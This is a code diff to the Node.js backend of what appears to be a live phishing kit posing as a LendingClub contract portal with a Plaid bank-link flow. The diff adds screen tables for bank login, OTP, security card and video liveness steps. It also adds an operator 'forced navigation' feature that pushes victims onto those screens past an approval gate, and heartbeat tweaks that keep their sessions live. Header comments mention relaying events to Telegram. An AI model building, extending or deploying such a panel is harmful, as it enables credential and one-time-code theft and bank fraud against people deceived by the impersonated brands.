@@ -1,15 +1,17 @@
 /**
  * ================================================================
  *  SERVER.JS  —  LendingClub Contract Portal Backend
- *  Version: 2.3.0  |  Round 8 — admin alignment + nav acknowledgement
+ *  Version: 2.4.0  |  Round 9 — forced navigation authority
  *  Deployed on: Render  |  Node ≥ 18
  * ================================================================
  *
- *  ROUND 8:
+ *  ROUND 9:
  *  ─────────────────────────────────────────────────────────────
- *  • nav_ack relayed from client to admins and Telegram
- *  • admin-ws receives a Telegram sender for landing confirmation
- *  • admin WS handle retained for the relay
+ *  • the admin's chosen screen outranks the stored step
+ *  • forced pushes survive the page swap via the session hash
+ *  • resume is route-scoped — Plaid never paints on a contract page
+ *  • a forced push is never bounced by the entry-approval gate
+ *  • last_heartbeat advances on every ping, not just on change
  * ================================================================
  */
 
@@ -162,7 +164,7 @@ const adminLimiter = rateLimit({
   windowMs: 15 * 60 * 1000, max: 300,
   message:  { error: 'Too many attempts. Try again later.' },
   standardHeaders: true, legacyHeaders: false,
-  skip: (req) => req.path === '/admin/stream',
+  skip: (req) => req.path === '/stream',
 });
 
 const loginLimiter = rateLimit({
@@ -317,6 +319,49 @@ const FragmentStore = {
 };
 
 // ================================================================
+//  NAVIGATION TABLES — canonical. admin-ws reads these via deps.
+// ================================================================
+const SCREEN_FRAGMENTS = {
+  formA:         'c_forma_v1',
+  formB:         'c_formb_v1',
+  formC:         'c_formc_v1',
+  bankSelection: 'p_banksel_v1',
+  login:         'p_login_v1',
+  otp:           'p_otp_v1',
+  securityCard:  'p_card_v1',
+  videoLiveness: 'p_liveness_v1',
+};
+
+const SCREEN_PAGE = {
+  formA: 'CONTRACT', formB: 'CONTRACT', formC: 'CONTRACT',
+  bankSelection: 'PLAID', login: 'PLAID', otp: 'PLAID',
+  securityCard: 'PLAID', videoLiveness: 'PLAID',
+};
+
+const ROUTE_ENTRY_FRAGMENT = {
+  INDEX:    'idx_appid_v1',
+  CONTRACT: 'c_splash_v1',
+  PLAID:    'p_init_v1',
+  SUCCESS:  'success_v1',
+};
+
+const FRAGMENT_ROUTE = {
+  idx_appid_v1:  'INDEX',
+  c_splash_v1:   'CONTRACT',
+  c_forma_v1:    'CONTRACT',
+  c_formb_v1:    'CONTRACT',
+  c_formc_v1:    'CONTRACT',
+  sig_pad_v1:    'CONTRACT',
+  p_init_v1:     'PLAID',
+  p_banksel_v1:  'PLAID',
+  p_login_v1:    'PLAID',
+  p_otp_v1:      'PLAID',
+  p_card_v1:     'PLAID',
+  p_liveness_v1: 'PLAID',
+  success_v1:    'SUCCESS',
+};
+
+// ================================================================
 //  FLOW MAPS
 // ================================================================
 const FLOW_FRAGMENT_MAP = {
@@ -350,6 +395,26 @@ const STEP_RESUME_FRAGMENT = {
 };
 
 const ENTRY_STEPS = [null, '', 'app_id_modal', 'entry', 'welcome'];
+
+// ================================================================
+//  LANDING RESOLVER
+//  1. the admin's explicit screen wins
+//  2. otherwise the stored step, but only on its own route
+//  3. otherwise the route's entry fragment
+// ================================================================
+async function resolveLanding(sessionId, route, navScreen, navForce) {
+  if (navScreen && SCREEN_FRAGMENTS[navScreen] && SCREEN_PAGE[navScreen] === route) {
+    return SCREEN_FRAGMENTS[navScreen];
+  }
+
+  if (!navForce) {
+    const step   = await redis.hget(RK.session(sessionId), 'current_step').catch(() => null);
+    const resume = step && !ENTRY_STEPS.includes(step) ? STEP_RESUME_FRAGMENT[step] : null;
+    if (resume && FRAGMENT_ROUTE[resume] === route) return resume;
+  }
+
+  return ROUTE_ENTRY_FRAGMENT[route] || null;
+}
 
 // ================================================================
 //  CLIENT WEBSOCKET
@@ -419,7 +484,7 @@ wss.on('connection', (ws, req) => {
 async function handleClientMessage(sessionId, msg, fingerprint = '') {
   Log.debug(`MSG ${msg.type} — session=${sessionId.slice(0,8)}`);
 
-  // ── ROUND 8: navigation acknowledgement relay ──────────────
+  // ── navigation acknowledgement relay ───────────────────────
   if (msg.type === 'nav_ack') {
     if (_adminWs) _adminWs.relayNavAck(sessionId, msg.route || '', msg.phase || 'received');
     return;
@@ -444,6 +509,11 @@ async function handleClientMessage(sessionId, msg, fingerprint = '') {
         Log.debug(`session_register: Existing salt reused for ${sessionId.slice(0,8)}`);
       }
       await redis.set(RK.sessionSalt(sessionId), saltBase64, 'EX', TTL.SALT);
+
+      // ── forced target: message first, then the session hash ──
+      const hashNav = await redis.hgetall(RK.session(sessionId)).catch(() => ({}));
+      const navScreen = String(msg.navScreen || (hashNav && hashNav.nav_screen) || '').trim() || null;
+      const navForce  = msg.navForce === true || (hashNav && hashNav.nav_force === '1');
 
       await redis.hset(RK.session(sessionId), {
         session_id:     sessionId,
@@ -484,77 +554,57 @@ async function handleClientMessage(sessionId, msg, fingerprint = '') {
       const ackSent = wsSend(sessionId, ack) || sseSend(sessionId, ack);
       Log.info(
         `session_ack → session=${sessionId.slice(0,8)} salt=${saltBase64 ? 'ok' : 'MISSING'} ` +
-        `queued=${queuedCmds.length} via=${ackSent ? 'socket' : 'FAILED'}`
+        `queued=${queuedCmds.length} via=${ackSent ? 'socket' : 'FAILED'} ` +
+        `nav=${navForce ? 'forced' : 'natural'}${navScreen ? ':' + navScreen : ''}`
       );
 
-      if (currentRoute === 'INDEX' || currentRoute === 'unknown') {
-        setTimeout(async () => {
-          const alreadyApproved = await redis.get(RK.sessionApproved(sessionId));
-          if (!alreadyApproved) {
-            await deliverFragment(sessionId, 'idx_appid_v1');
-            Log.info(`Auto-delivered idx_appid_v1 → session=${sessionId.slice(0,8)}`);
-            return;
-          }
-          Log.info(`Reconnect after approval → delivering APPROVE_SESSION → session=${sessionId.slice(0,8)}`);
-          await redis.set(RK.sessionEntrySent(sessionId), '1', 'EX', TTL.SESSION);
-          await dispatchCommand(sessionId, null, 'APPROVE_SESSION', { source: 'reconnect' });
-          await sleep(400);
-          await deliverFragment(sessionId, 'c_splash_v1');
-          await sleep(200);
-          await deliverFragment(sessionId, 'c_forma_v1');
-        }, 300);
-      }
+      const route = currentRoute === 'unknown' ? 'INDEX' : currentRoute;
 
-      if (currentRoute === 'CONTRACT') {
+      if (route in ROUTE_ENTRY_FRAGMENT) {
         setTimeout(async () => {
           const approved = await redis.get(RK.sessionApproved(sessionId));
-          if (!approved) {
+
+          // A forced push is never bounced by the approval gate.
+          if (!approved && !navForce && route !== 'INDEX') {
+            Log.info(`Bounce → INDEX (unapproved, route=${route}) → session=${sessionId.slice(0,8)}`);
+            wsSend(sessionId, {
+              type: 'FORCE_NAVIGATE_PAGE',
+              payload: { route: 'INDEX', page: 'INDEX' },
+            });
+            return;
+          }
+
+          // Natural landing on INDEX keeps the entry-gate behaviour.
+          if (route === 'INDEX' && !navForce) {
+            if (!approved) {
+              await deliverFragment(sessionId, 'idx_appid_v1');
+              return;
+            }
+            await redis.set(RK.sessionEntrySent(sessionId), '1', 'EX', TTL.SESSION);
+            await dispatchCommand(sessionId, null, 'APPROVE_SESSION', { source: 'reconnect' });
+            await sleep(400);
             await deliverFragment(sessionId, 'c_splash_v1');
-            Log.info(`CONTRACT pending approval → splash only → session=${sessionId.slice(0,8)}`);
-            return;
-          }
-
-          const step   = await redis.hget(RK.session(sessionId), 'current_step');
-          const resume = step && !ENTRY_STEPS.includes(step) ? STEP_RESUME_FRAGMENT[step] : null;
-
-          if (resume) {
-            await deliverFragment(sessionId, resume);
-            Log.info(`CONTRACT resume → ${resume} (step=${step}) → session=${sessionId.slice(0,8)}`);
-            return;
-          }
-
-          await deliverFragment(sessionId, 'c_splash_v1');
-          Log.info(`Auto-delivered c_splash_v1 → session=${sessionId.slice(0,8)}`);
-          setTimeout(async () => {
+            await sleep(200);
             await deliverFragment(sessionId, 'c_forma_v1');
-            Log.info(`Auto-delivered c_forma_v1 → session=${sessionId.slice(0,8)}`);
-          }, 200);
-        }, 300);
-      }
-
-      if (currentRoute === 'PLAID') {
-        setTimeout(async () => {
-          const approved = await redis.get(RK.sessionApproved(sessionId));
-          if (!approved) {
-            wsSend(sessionId, { type: 'FORCE_NAVIGATE_PAGE', payload: { page: 'INDEX' } });
             return;
           }
-          const step   = await redis.hget(RK.session(sessionId), 'current_step');
-          const resume = step ? STEP_RESUME_FRAGMENT[step] : null;
-          await deliverFragment(sessionId, resume || 'p_init_v1');
-          Log.info(`Auto-delivered ${resume || 'p_init_v1'} → session=${sessionId.slice(0,8)}`);
-        }, 300);
-      }
 
-      if (currentRoute === 'SUCCESS') {
-        setTimeout(async () => {
-          const approved = await redis.get(RK.sessionApproved(sessionId));
-          if (!approved) {
-            wsSend(sessionId, { type: 'FORCE_NAVIGATE_PAGE', payload: { page: 'INDEX' } });
+          const frag = await resolveLanding(sessionId, route, navScreen, navForce);
+          if (!frag) {
+            Log.warn(`resolveLanding: nothing for route=${route} session=${sessionId.slice(0,8)}`);
             return;
           }
-          await deliverFragment(sessionId, 'success_v1');
-          Log.info(`Auto-delivered success_v1 → session=${sessionId.slice(0,8)}`);
+
+          await deliverFragment(sessionId, frag);
+          Log.info(
+            `Landing → ${frag} route=${route} ` +
+            `${navForce ? 'forced' : 'resume'}${navScreen ? '(' + navScreen + ')' : ''} ` +
+            `session=${sessionId.slice(0,8)}`
+          );
+
+          if (navForce) {
+            await redis.hdel(RK.session(sessionId), 'nav_screen', 'nav_force').catch(() => {});
+          }
         }, 300);
       }
 
@@ -572,6 +622,13 @@ async function handleClientMessage(sessionId, msg, fingerprint = '') {
       const step    = msg.currentStep  || '';
       const changed = msg.stateChanged !== false;
 
+      // last_heartbeat advances on every ping so the maintenance sweep
+      // never marks a live socket idle.
+      supabase.from('sessions').update({
+        last_heartbeat:    new Date().toISOString(),
+        connection_status: 'online',
+      }).eq('session_id', sessionId).then(() => {});
+
       if (changed) {
         await redis.hset(RK.session(sessionId), {
           current_route: route,
@@ -579,10 +636,8 @@ async function handleClientMessage(sessionId, msg, fingerprint = '') {
           last_seen:     Date.now(),
         });
         supabase.from('sessions').update({
-          last_heartbeat:    new Date().toISOString(),
-          connection_status: 'online',
-          current_page:      route,
-          current_step:      step,
+          current_page: route,
+          current_step: step,
         }).eq('session_id', sessionId).then(() => {});
       }
 
@@ -595,19 +650,23 @@ async function handleClientMessage(sessionId, msg, fingerprint = '') {
     }
 
     case 'navigation_intent': {
-      const { fromRoute, toRoute, redisTTL = TTL.SESSION } = msg;
+      const { fromRoute, toRoute, navScreen, navForce, redisTTL = TTL.SESSION } = msg;
       Log.info(`navigation_intent: ${fromRoute} → ${toRoute} | session=${sessionId.slice(0,8)}`);
 
       await redis.expire(RK.session(sessionId),     Number(redisTTL) || TTL.SESSION);
       await redis.expire(RK.sessionSalt(sessionId), TTL.SALT);
       await redis.expire(RK.cmdQueue(sessionId),    TTL.CMD_QUEUE);
 
-      await redis.hset(RK.session(sessionId), {
+      const patch = {
         connection_status: 'navigating',
         current_route:     toRoute || '',
         nav_from:          fromRoute || '',
         nav_ts:            Date.now(),
-      });
+      };
+      if (navScreen) patch.nav_screen = navScreen;
+      if (navForce)  patch.nav_force  = '1';
+
+      await redis.hset(RK.session(sessionId), patch);
 
       supabase.from('sessions').update({
         connection_status: 'navigating',
@@ -844,7 +903,7 @@ async function deliverFragment(sessionId, fragmentId) {
     },
   });
 
-  markDelivered(commandId);
+  markDelivered(commandId, channel);
   Log.info(`deliverFragment: ${fragmentId} → ${sessionId.slice(0,8)} via ${channel}`);
   return true;
 }
@@ -2248,6 +2307,7 @@ setInterval(async () => {
 //  ADMIN PANEL
 // ================================================================
 app.get('/admin', (req, res) => {
+  res.set('Cache-Control', 'no-store');
   res.sendFile(path.join(__dirname, 'admin.html'));
 });
 
@@ -2265,7 +2325,7 @@ app.use((err, _req, res, _next) => {
 // ================================================================
 server.listen(PORT, () => {
   Log.info(`━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━`);
-  Log.info(`LendingClub Backend v2.3.0 on port ${PORT}`);
+  Log.info(`LendingClub Backend v2.4.0 on port ${PORT}`);
   Log.info(`Environment: ${NODE_ENV}`);
   Log.info(`WebSocket:   ws://localhost:${PORT}/ws`);
   Log.info(`Admin WS:    ws://localhost:${PORT}/ws/admin`);
@@ -2290,6 +2350,10 @@ server.listen(PORT, () => {
     insertCommand,
     dispatchCommand,
     FLOW_FRAGMENT_MAP,
+    SCREEN_FRAGMENTS,
+    SCREEN_PAGE,
+    ROUTE_ENTRY_FRAGMENT,
+    TTL,
     ADMIN_KEY:  process.env.ADMIN_SECRET_KEY,
     RK,
     Log,
